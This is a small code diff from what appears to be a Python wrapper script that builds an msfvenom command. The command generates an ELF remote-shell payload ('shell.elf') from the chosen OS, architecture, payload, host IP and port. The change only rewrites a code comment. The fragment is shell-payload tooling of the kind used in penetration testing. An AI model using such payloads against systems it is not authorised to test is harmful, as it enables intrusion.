@@ -97,7 +97,7 @@ for index, item in enumerate(options, start=1):
 choice = user_choice(options, "Choose your interface: ")
 ip = get_ip(options[choice])
 
-# Build the final msfvenom command with the selected host/port and output file.
+# Build the final msfvenom with the selected operating system, architecture, payload, host, and port and output file.
 command = f"msfvenom -p {operating_system}/{architecture}/{payload} RHOST={ip} LPORT={port} -f elf > shell.elf"
 
 print("Generating shell...")
